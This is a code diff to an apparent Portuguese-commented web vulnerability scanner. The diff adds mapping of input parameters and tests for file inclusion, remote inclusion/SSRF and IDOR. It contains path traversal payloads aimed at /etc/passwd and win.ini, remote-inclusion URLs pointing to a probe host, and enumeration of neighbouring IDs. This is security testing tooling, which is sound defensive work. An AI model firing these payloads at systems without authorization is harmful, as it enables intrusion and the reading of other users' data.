@@ -40,6 +40,16 @@ SQL_RX = re.compile("|".join(SQL_ERRORS), re.I)
 REDIRECT_PARAMS = ("url", "redirect", "redir", "next", "return", "returnurl", "goto", "dest", "destination", "continue")
 EVIL_HOST = "c4du-redir.example.com"
 
+LFI_PAYLOADS = ["../../../../../../../../etc/passwd", "....//....//....//....//etc/passwd",
+                "..%2f..%2f..%2f..%2f..%2f..%2fetc%2fpasswd", "/etc/passwd",
+                "..\\..\\..\\..\\..\\windows\\win.ini"]
+LFI_RX = re.compile(r"root:.*:0:0:|\[fonts\]|\[extensions\]|for 16-bit app support", re.I)
+RFI_HOST = "c4du-rfi-probe.example.com"
+RFI_RX = re.compile(r"failed to open stream|getaddrinfo failed|URL file-access|allow_url_(include|fopen)|"
+                    r"php_network_getaddresses|SimpleXMLElement|file_get_contents\(", re.I)
+IDOR_PARAMS = ("id", "uid", "user", "user_id", "userid", "account", "acc", "doc", "document", "file",
+               "fileid", "order", "orderid", "invoice", "no", "num", "pid", "cid", "gid", "key")
+
 
 class _LinkForm(HTMLParser):
     def __init__(self):
@@ -81,18 +91,46 @@ class WebScan(Module):
 
     def run(self, ctx: Context) -> None:
         self.sess.headers["User-Agent"] = ctx.options.get("user_agent", "Mozilla/5.0 (c4duceus-scanner)")
-        max_pages = ctx.options.get("crawl_max_pages", 60 if ctx.options.get("profile") == "full" else 25)
+        max_pages = int(ctx.opt("crawl_max_pages", 60 if ctx.options.get("profile") == "full" else 25))
         results = {}
         for host, port, scheme in list(ctx.web_services()):
             base = f"{scheme}://{host}" + ("" if (scheme, port) in (("http", 80), ("https", 443)) else f":{port}")
             self.log.info("crawl %s", base)
             pages, params, forms = self._crawl(ctx, base, host, max_pages)
-            result(self.log, "%s: %d páginas, %d endpoints com parâmetro, %d formulários",
-                   base, len(pages), len(params), len(forms))
-            tested = self._test(ctx, host, port, base, params, forms)
+            surface = self._attack_surface(params, forms)
+            # guarda a superfície de ataque ANTES de testar, para não se perder se o scan parar
             results[base] = {"pages": sorted(pages)[:300], "param_endpoints": sorted(params)[:200],
-                             "forms": len(forms), "tests": tested}
+                             "forms": [{"action": f["action"], "method": f["method"],
+                                        "inputs": [i["name"] for i in f["inputs"]]} for f in forms[:120]],
+                             "attack_surface": surface, "tests": {}}
+            ctx.data[self.name] = results
+            ctx.workspace.save_state(ctx.to_dict())
+            self._print_surface(base, pages, surface)
+            results[base]["tests"] = self._test(ctx, host, port, base, params, forms)
+            ctx.data[self.name] = results
         ctx.data[self.name] = results
+
+    def _attack_surface(self, params, forms):
+        """Lista de vetores de input (candidatos a XSS/SQLi/etc.): URL + método + parâmetros."""
+        surface = []
+        for url in sorted(params):
+            import urllib.parse as _up
+            qs = list(_up.parse_qs(_up.urlparse(url).query).keys())
+            surface.append({"url": url.split("?")[0], "method": "GET", "params": qs, "via": "query"})
+        for f in forms:
+            names = [i["name"] for i in f["inputs"] if i.get("type") not in ("submit", "button")]
+            if names:
+                surface.append({"url": f["action"], "method": f["method"].upper(), "params": names, "via": "form"})
+        return surface
+
+    def _print_surface(self, base, pages, surface):
+        from c4duceus.core.logger import get_logger
+        log = get_logger("c4duceus.results")
+        result(log, "%s: %d páginas rastreadas, %d vetores de input", base, len(pages), len(surface))
+        if surface:
+            result(log, "--- superfície de ataque (candidatos a XSS/SQLi/LFI/etc.) ---")
+            for v in surface[:50]:
+                result(log, "  %-4s %s  ?%s", v["method"], v["url"], ",".join(v["params"]))
 
     # ------------------------------------------------------------------ crawl
     def _crawl(self, ctx, base, host, max_pages):
@@ -155,7 +193,7 @@ class WebScan(Module):
 
     # ------------------------------------------------------------------ testes
     def _test(self, ctx, host, port, base, param_urls, forms):
-        tested = {"xss": [], "sqli": [], "open_redirect": []}
+        tested = {"xss": [], "sqli": [], "open_redirect": [], "lfi": [], "rfi": [], "idor": []}
         targets = []  # (method, action, params_dict, param_name)
         for url in list(param_urls)[:120]:
             parsed = up.urlparse(url)
@@ -176,8 +214,12 @@ class WebScan(Module):
             seen_param.add(key)
             self._test_xss(ctx, host, port, method, action, data, name, tested)
             self._test_sqli(ctx, host, port, method, action, data, name, tested)
+            self._test_lfi(ctx, host, port, method, action, data, name, tested)
+            self._test_rfi(ctx, host, port, method, action, data, name, tested)
             if name.lower() in REDIRECT_PARAMS:
                 self._test_redirect(ctx, host, port, method, action, data, name, tested)
+            if name.lower() in IDOR_PARAMS and str(data.get(name, "")).strip().lstrip("-").isdigit():
+                self._test_idor(ctx, host, port, method, action, data, name, tested)
         return tested
 
     def _send(self, method, action, data, name, value):
@@ -232,3 +274,61 @@ class WebScan(Module):
                                 module=self.name, detail=f"Parâmetro '{name}' redireciona para host externo ({loc}) em {action}.",
                                 references=["https://owasp.org/www-community/attacks/Unvalidated_Redirects_and_Forwards_Cheat_Sheet"])
                 return
+
+    def _test_lfi(self, ctx, host, port, method, action, data, name, tested):
+        for payload in LFI_PAYLOADS:
+            r = self._send(method, action, data, name, payload)
+            if r is not None and LFI_RX.search(r.text):
+                where = f"{action} [{method.upper()} {name}]"
+                tested["lfi"].append(where)
+                result(self.log, "LFI / path traversal: %s  payload=%s", where, payload)
+                ctx.add_finding(title="Possível LFI / path traversal", severity="high", host=host, port=port,
+                                module=self.name,
+                                detail=f"Parâmetro '{name}' retornou conteúdo de arquivo do sistema com {payload!r} em {action}.",
+                                references=["https://owasp.org/www-community/attacks/Path_Traversal"])
+                return
+
+    def _test_rfi(self, ctx, host, port, method, action, data, name, tested):
+        for val in (f"http://{RFI_HOST}/x", f"https://{RFI_HOST}/x"):
+            r = self._send(method, action, data, name, val)
+            if r is not None and RFI_RX.search(r.text):
+                where = f"{action} [{method.upper()} {name}]"
+                tested["rfi"].append(where)
+                result(self.log, "RFI/SSRF (tentativa de busca remota): %s", where)
+                ctx.add_finding(title="Possível RFI / SSRF", severity="high", host=host, port=port,
+                                module=self.name,
+                                detail=f"Parâmetro '{name}' tentou buscar uma URL externa ({val}) em {action} (erro de inclusão/stream remoto).",
+                                references=["https://owasp.org/www-community/attacks/Server_Side_Request_Forgery"])
+                return
+
+    def _test_idor(self, ctx, host, port, method, action, data, name, tested):
+        """Heurística de IDOR: parâmetro de identificador numérico cujo vizinho (id±1)
+        retorna outro recurso válido (200, corpo diferente, sem erro de autorização).
+        É um indício para checagem manual, não uma confirmação."""
+        try:
+            cur = int(str(data.get(name)).strip())
+        except (TypeError, ValueError):
+            return
+        base = self._send(method, action, data, name, str(cur))
+        if base is None or base.status_code != 200:
+            return
+        hits = []
+        for other in (cur - 1, cur + 1):
+            if other < 0:
+                continue
+            r = self._send(method, action, data, name, str(other))
+            if r is None or r.status_code != 200:
+                continue
+            low = r.text.lower()
+            if "unauthor" in low or "forbidden" in low or "acesso negado" in low or "no record" in low:
+                continue
+            if r.text and r.text != base.text and abs(len(r.text) - len(base.text)) < max(2000, len(base.text)):
+                hits.append(other)
+        if hits:
+            where = f"{action} [{method.upper()} {name}]"
+            tested["idor"].append(where)
+            result(self.log, "Possível IDOR: %s  (ids vizinhos acessíveis: %s)", where, hits)
+            ctx.add_finding(title="Possível IDOR (referência direta a objeto)", severity="medium", host=host, port=port,
+                            module=self.name,
+                            detail=f"Parâmetro de ID '{name}' em {action}: valores vizinhos ({', '.join(map(str, hits))}) retornam outros recursos sem bloqueio aparente. Validar manualmente.",
+                            references=["https://owasp.org/www-community/attacks/Insecure_Direct_Object_References"])
